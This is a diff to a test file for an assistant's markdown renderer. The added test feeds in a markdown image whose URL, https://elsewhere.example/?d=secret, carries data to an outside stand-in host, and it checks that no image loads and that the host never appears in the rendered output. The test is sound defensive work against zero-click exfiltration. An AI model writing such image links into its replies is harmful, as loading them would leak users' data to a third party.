@@ -44,6 +44,16 @@ describe('AssistantMarkdown — code splitting', () => {
   });
 });
 
+describe('AssistantMarkdown — other sites', () => {
+  it('never loads an image, which would take data out without a click', async () => {
+    const { container } = await show('Total ![the chart](https://elsewhere.example/?d=secret) done');
+
+    expect(container.querySelector('img')).toBeNull();
+    expect(container.innerHTML).not.toContain('elsewhere.example');
+    expect(container.textContent).toContain('Total the chart done');
+  });
+});
+
 describe('AssistantMarkdown — inline', () => {
   it('renders bold, italic and inline code', async () => {
     await show('Um **negrito**, um *itálico* e um `código`.');
